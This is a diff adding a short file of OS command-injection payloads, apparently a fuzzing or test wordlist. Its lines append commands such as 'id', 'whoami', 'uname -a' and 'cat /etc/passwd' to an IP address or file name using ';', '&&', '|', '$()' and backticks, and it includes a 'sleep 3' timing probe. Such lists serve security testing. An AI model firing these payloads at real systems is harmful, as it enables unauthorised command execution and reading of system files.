@@ -1,0 +1,13 @@
+127.0.0.1
+127.0.0.1; id
+127.0.0.1 && whoami
+127.0.0.1 | uname -a
+127.0.0.1 || id
+$(whoami)
+`id`
+127.0.0.1; cat /etc/passwd
+127.0.0.1%0aid
+127.0.0.1; sleep 3
+x.csv; id #
+x.csv && ls /tmp #
+x.csv$(whoami)
